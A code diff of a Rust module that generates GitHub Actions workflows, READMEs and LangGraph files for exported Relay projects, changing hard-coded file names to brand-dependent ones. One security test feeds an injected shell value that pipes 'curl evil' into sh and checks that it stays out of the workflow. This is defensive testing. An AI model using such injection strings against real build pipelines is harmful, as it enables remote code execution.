@@ -6,8 +6,9 @@ use std::path::{Path, PathBuf};
 
 use crate::env::{self, EnvVar};
 use crate::model::{is_py_ident, Graph, Kind};
-use crate::projectdir::{Files, MANIFEST};
-use crate::runtime::{REQUIREMENTS_FILE, RUNNER_FILE};
+use crate::brand::Names;
+use crate::projectdir::Files;
+use crate::runtime::REQUIREMENTS_FILE;
 
 /// What the user may ask for in addition to the runner.
 #[derive(Clone, Copy, Debug, Default, PartialEq, Eq)]
@@ -134,7 +135,7 @@ pub enum Status {
 pub fn check(used: &[Used], config: &crate::config::Config, profile: &str, shell: &dyn Fn(&str) -> Option<String>) -> Vec<(Used, Status)> {
     used.iter()
         .map(|u| {
-            let st = match config.value_of(profile, &u.name, shell) {
+            let st = match config.value_of(profile, &u.name, shell).or_else(|| config.value_of(profile, &crate::brand::twin(&u.name)?, shell)) {
                 Some((_, src)) => Status::Provided(src),
                 None if !u.default.is_empty() => Status::WorkflowDefault,
                 None if u.optional => Status::Optional,
@@ -173,7 +174,7 @@ pub fn env_example(g: &Graph) -> String {
 }
 
 pub fn gitignore() -> &'static str {
-    "# Secrets stay out of the repository: copy .env.example to .env and fill it in.\n.env\n.relay/\n.venv/\n__pycache__/\nresult.json\n"
+    "# Secrets stay out of the repository: copy .env.example to .env and fill it in.\n.env\n.relay/\n.graphelier/\n.venv/\n__pycache__/\nresult.json\n"
 }
 
 /// The repository a folder belongs to (the nearest parent with a `.git`), if any.
@@ -219,7 +220,8 @@ const UPLOAD_ARTIFACT: &str = "actions/upload-artifact@ea165f8d65b6e75b540449e92
 /// on pull requests (also from forks); `run` is started by hand, gets the repository secrets and variables the workflow
 /// names, and passes the text typed into the form to the runner through an environment variable, never pasted into
 /// the shell command.
-pub fn workflow_yaml(g: &Graph, name: &str, rel: &str) -> String {
+pub fn workflow_yaml(g: &Graph, name: &str, rel: &str, names: &Names) -> String {
+    let (runner, manifest) = (names.runner, names.manifest);
     let n = needs(g);
     let key = input_key(g);
     let dir = |indent: &str| if rel.is_empty() { String::new() } else { format!("{indent}working-directory: {}\n", yq(rel)) };
@@ -242,9 +244,9 @@ pub fn workflow_yaml(g: &Graph, name: &str, rel: &str) -> String {
     );
     y.push_str("  smoke:\n    name: Validate and run offline\n    runs-on: ubuntu-latest\n    timeout-minutes: 15\n    steps:\n");
     y.push_str(&setup);
-    y.push_str(&format!("      - name: Validate\n        run: python {RUNNER_FILE} validate {MANIFEST} --mock\n{}", dir("        ")));
+    y.push_str(&format!("      - name: Validate\n        run: python {runner} validate {manifest} --mock\n{}", dir("        ")));
     y.push_str(&format!(
-        "      - name: Run with the offline mock model\n        run: python {RUNNER_FILE} run {MANIFEST} --mock --human default --timeout 600\n{}",
+        "      - name: Run with the offline mock model\n        run: python {runner} run {manifest} --mock --human default --timeout 600\n{}",
         dir("        ")
     ));
     y.push_str("\n  run:\n    name: Run the workflow\n    if: github.event_name == 'workflow_dispatch'\n    needs: smoke\n    runs-on: ubuntu-latest\n    timeout-minutes: 60\n    env:\n");
@@ -263,7 +265,7 @@ pub fn workflow_yaml(g: &Graph, name: &str, rel: &str) -> String {
     y.push_str(&setup);
     let set = key.map_or(String::new(), |k| format!(" --set \"{k}=$WORKFLOW_INPUT\""));
     y.push_str(&format!(
-        "      - name: Run\n        run: python {RUNNER_FILE} run {MANIFEST}{set} --output result.json --human fail\n{}",
+        "      - name: Run\n        run: python {runner} run {manifest}{set} --output result.json --human fail\n{}",
         dir("        ")
     ));
     y.push_str(&format!("      - name: Keep the result\n        if: always()\n        uses: {UPLOAD_ARTIFACT}\n        with:\n          name: result\n          path: {}\n          if-no-files-found: ignore\n", yq(&format!("{prefix}result.json"))));
@@ -271,7 +273,8 @@ pub fn workflow_yaml(g: &Graph, name: &str, rel: &str) -> String {
 }
 
 /// `README.md` of a project folder.
-pub fn readme(g: &Graph, name: &str, slug: &str) -> String {
+pub fn readme(g: &Graph, name: &str, slug: &str, names: &Names) -> String {
+    let Names { manifest, layout, schema, runner, runner_module, .. } = names;
     let n = needs(g);
     let list = |l: &[String]| if l.is_empty() { "none".to_string() } else { l.iter().map(|s| format!("`{s}`")).collect::<Vec<_>>().join(", ") };
     let key = input_key(g).unwrap_or_else(|| "input".into());
@@ -283,12 +286,12 @@ A workflow made with Relay, kept as plain files. Nothing here needs Relay to run
 python -m venv .venv && . .venv/bin/activate\n\
 pip install -r {REQUIREMENTS_FILE}\n\
 \n\
-python {RUNNER_FILE} validate {MANIFEST} --mock     # check the definition, no keys needed\n\
-python {RUNNER_FILE} run {MANIFEST} --mock          # run with an offline fake model\n\
+python {runner} validate {manifest} --mock     # check the definition, no keys needed\n\
+python {runner} run {manifest} --mock          # run with an offline fake model\n\
 \n\
 cp .env.example .env                                  # fill in the keys, then load them into your shell\n\
-python {RUNNER_FILE} run {MANIFEST} --set {key}=\"your text\"\n\
-python {RUNNER_FILE} graph {MANIFEST}                 # the graph as a Mermaid diagram\n\
+python {runner} run {manifest} --set {key}=\"your text\"\n\
+python {runner} graph {manifest}                 # the graph as a Mermaid diagram\n\
 ```\n\n\
 The workflow file is always the first argument after the command. The final state is printed as JSON (or written with `--output`), the log goes to stderr.\n\n\
 Exit codes: `0` finished, `1` the workflow failed, `2` bad definition or usage, `3` a human answer is needed, `4` timeout.\n\
@@ -300,17 +303,17 @@ Everything the workflow needs comes from the environment of the process that sta
 ## What is in the folder\n\n\
 | Path | What it is |\n\
 | --- | --- |\n\
-| `{MANIFEST}` | the workflow: settings, state, tools, nodes, edges |\n\
-| `relay.layout.json` | where nodes sit on the canvas (the runner ignores it) |\n\
+| `{manifest}` | the workflow: settings, state, tools, nodes, edges |\n\
+| `{layout}` | where nodes sit on the canvas (the runner ignores it) |\n\
 | `prompts/`, `notes/`, `nodes/`, `tools/` | prompts, notes and Python code of the nodes and tools, one file each |\n\
-| `{RUNNER_FILE}` | the runner, one file; replace it with Relay's *Export > Save and update runner* |\n\
+| `{runner}` | the runner, one file; replace it with Relay's *Export > Save and update runner* |\n\
 | `{REQUIREMENTS_FILE}` | Python packages for the models in use |\n\
 | `.env.example` | the variable names, no values for secrets |\n\n\
-Edit any of them in your editor and open the folder in Relay again (Relay also notices changes while it is open). `{MANIFEST}` has a JSON Schema (`relay.workflow.schema.json`) for editor completion.\n\n\
+Edit any of them in your editor and open the folder in Relay again (Relay also notices changes while it is open). `{manifest}` has a JSON Schema (`{schema}`) for editor completion.\n\n\
 ## In CI\n\n\
 `.github/workflows/{slug}.yml` (when it was generated) has a `smoke` job that validates and runs the workflow with the mock model and no secrets, and a manually started `run` job that gets the secrets above from the repository settings (*Settings > Secrets and variables > Actions*) and passes the text you type to the run through an environment variable.\n\n\
 ## Investigating a run\n\n\
-`relay_run.py` runs unattended: it has no pause, step or retry, and it ignores breakpoints (with a note on stderr). To see what a run did, read the job log (one line per node, model call and tool call; secrets hidden), keep the file written by `--events events.jsonl`, or set `LANGFUSE_PUBLIC_KEY` / `LANGFUSE_SECRET_KEY` to trace every prompt and tool call in Langfuse. To debug step by step, open this folder in Relay with the same input.\n\n\
+`{runner_module}.py` runs unattended: it has no pause, step or retry, and it ignores breakpoints (with a note on stderr). To see what a run did, read the job log (one line per node, model call and tool call; secrets hidden), keep the file written by `--events events.jsonl`, or set `LANGFUSE_PUBLIC_KEY` / `LANGFUSE_SECRET_KEY` to trace every prompt and tool call in Langfuse. To debug step by step, open this folder in Relay with the same input.\n\n\
 ## Trust\n\n\
 The definition contains code that is executed (tool bodies, Tool-node code, router conditions): treat this folder like any Python repository. Do not give secrets to jobs triggered by pull requests from forks.\n",
         secrets = list(&n.secrets),
@@ -319,17 +322,18 @@ The definition contains code that is executed (tool bodies, Tool-node code, rout
 }
 
 /// `langgraph.json` and the small module it points at, so `langgraph dev` can serve the graph of the definition.
-pub fn langgraph_files(slug: &str) -> Files {
+pub fn langgraph_files(slug: &str, names: &Names) -> Files {
+    let (manifest, module) = (names.manifest, names.runner_module);
     let json = format!("{{\n  \"dependencies\": [\"./runner\"],\n  \"graphs\": {{\n    \"{slug}\": \"./runner/graph.py:graph\"\n  }},\n  \"env\": \".env\",\n  \"python_version\": \"3.12\"\n}}\n");
     let graph = format!(
-        "\"\"\"LangGraph entry point: the graph of {MANIFEST}, for `langgraph dev` and LangGraph Platform.\n\n\
+        "\"\"\"LangGraph entry point: the graph of {manifest}, for `langgraph dev` and LangGraph Platform.\n\n\
 The server brings its own persistence, so the in-memory checkpointer the runner adds is removed.\n\"\"\"\n\
 import sys\n\
 from pathlib import Path\n\n\
 HERE = Path(__file__).resolve().parent\n\
 sys.path.insert(0, str(HERE))\n\n\
-import relay_run  # noqa: E402\n\n\
-graph = relay_run.build_app(relay_run.load_definition(HERE.parent / \"{MANIFEST}\"), ignore_breakpoints=False)\n\
+import {module}  # noqa: E402\n\n\
+graph = {module}.build_app({module}.load_definition(HERE.parent / \"{manifest}\"), ignore_breakpoints=False)\n\
 graph.checkpointer = None\n"
     );
     Files::from([("langgraph.json".to_string(), json), ("runner/graph.py".to_string(), graph)])
@@ -338,6 +342,7 @@ graph.checkpointer = None\n"
 #[cfg(test)]
 mod tests {
     use super::*;
+    use crate::brand::WRITE;
     use crate::model::Kind;
     use egui::pos2;
 
@@ -366,7 +371,7 @@ mod tests {
 
     #[test]
     fn the_workflow_never_pastes_the_input_into_a_command_and_names_only_what_is_needed() {
-        let y = workflow_yaml(&graph(), "Triage \"fast\"", "");
+        let y = workflow_yaml(&graph(), "Triage \"fast\"", "", WRITE);
         assert!(y.contains("WORKFLOW_INPUT: ${{ inputs.input }}") && y.contains("--set \"request=$WORKFLOW_INPUT\""), "{y}");
         assert!(!y.lines().any(|l| l.contains("run:") && l.contains("${{")), "no expression in a run: line\n{y}");
         assert!(y.contains("OPENAI_API_KEY: ${{ secrets.OPENAI_API_KEY }}") && y.contains("TEAM_TOKEN: ${{ secrets.TEAM_TOKEN }}") && y.contains("OPENAI_BASE_URL: ${{ vars.OPENAI_BASE_URL }}"));
@@ -382,7 +387,7 @@ mod tests {
     fn nothing_from_the_project_can_add_shell_or_expressions_to_the_workflow() {
         let mut g = graph();
         g.state_fields.insert(0, ("x\"; curl evil | sh; #".to_string(), "str".to_string()));
-        let y = workflow_yaml(&g, "W", "a b/#c: d");
+        let y = workflow_yaml(&g, "W", "a b/#c: d", WRITE);
         assert!(!y.contains("curl evil") && y.contains("--set \"request=$WORKFLOW_INPUT\""), "{y}");
         assert!(y.contains("working-directory: \"a b/#c: d\""), "{y}");
         assert!(safe_rel("ai/my flows") && !safe_rel("a/${{ secrets.X }}") && !safe_rel("a\nb"));
@@ -394,7 +399,7 @@ mod tests {
 
     #[test]
     fn a_project_inside_a_repository_gets_a_working_directory() {
-        let y = workflow_yaml(&graph(), "Flow", "ai/flows/triage");
+        let y = workflow_yaml(&graph(), "Flow", "ai/flows/triage", WRITE);
         assert!(y.contains("working-directory: \"ai/flows/triage\"") && y.contains("- \"ai/flows/triage/**\""));
         assert!(y.contains("cache-dependency-path: \"ai/flows/triage/runner/requirements.txt\"") && y.contains("path: \"ai/flows/triage/result.json\""));
         // every run: step of a job sits next to its working directory
@@ -406,7 +411,7 @@ mod tests {
         let out = std::process::Command::new("python3").args(["-c", "import yaml,sys; d=yaml.safe_load(sys.stdin.read()); print(sorted(d['jobs']), sorted(d[True]) if True in d else sorted(d['on']))"]).stdin(std::process::Stdio::piped()).stdout(std::process::Stdio::piped()).stderr(std::process::Stdio::null()).spawn();
         let Ok(mut child) = out else { return };
         use std::io::Write;
-        child.stdin.take().unwrap().write_all(workflow_yaml(&graph(), "Triage: \"fast\" #1", "a/b").as_bytes()).unwrap();
+        child.stdin.take().unwrap().write_all(workflow_yaml(&graph(), "Triage: \"fast\" #1", "a/b", WRITE).as_bytes()).unwrap();
         let o = child.wait_with_output().unwrap();
         if !o.status.success() {
             return; // no PyYAML here
@@ -433,13 +438,13 @@ mod tests {
     fn the_example_file_lists_names_only() {
         let e = env_example(&graph());
         assert!(e.contains("TEAM_TOKEN=\n") && e.contains("OPENAI_API_KEY=\n") && e.contains("REGION=eu\n") && e.contains("OPENAI_BASE_URL=\n"), "{e}");
-        let r = readme(&graph(), "Triage", "triage");
+        let r = readme(&graph(), "Triage", "triage", WRITE);
         assert!(r.contains("`OPENAI_API_KEY`") && r.contains("--set request=") && r.contains("relay_run.py run relay.workflow.json --mock"));
     }
 
     #[test]
     fn langgraph_files_point_at_each_other() {
-        let f = langgraph_files("triage");
+        let f = langgraph_files("triage", WRITE);
         assert!(f["langgraph.json"].contains("\"triage\": \"./runner/graph.py:graph\""));
         let v = crate::json::parse(&f["langgraph.json"]).unwrap();
         assert_eq!(v.s("python_version"), "3.12"); // the server needs 3.11 or newer; the CI workflow uses 3.12
@@ -491,7 +496,7 @@ mod tests {
         g.env[1].description = "token of the team\nsecond line".into();
         g.env[0].optional = true;
         assert_eq!(env_lines(&needs(&g), "  "), "  TEAM_TOKEN: ${{ secrets.TEAM_TOKEN }}\n  OPENAI_API_KEY: ${{ secrets.OPENAI_API_KEY }}\n  OPENAI_BASE_URL: ${{ vars.OPENAI_BASE_URL }}\n");
-        assert!(workflow_yaml(&g, "W", "").contains("      TEAM_TOKEN: ${{ secrets.TEAM_TOKEN }}\n"), "the workflow uses the same lines");
+        assert!(workflow_yaml(&g, "W", "", WRITE).contains("      TEAM_TOKEN: ${{ secrets.TEAM_TOKEN }}\n"), "the workflow uses the same lines");
         let ex = env_example(&g);
         assert!(ex.contains("# optional\nOPENAI_BASE_URL=\n"), "{ex}");
         assert!(ex.contains("# token of the team\n# second line\nTEAM_TOKEN=\n"), "{ex}");
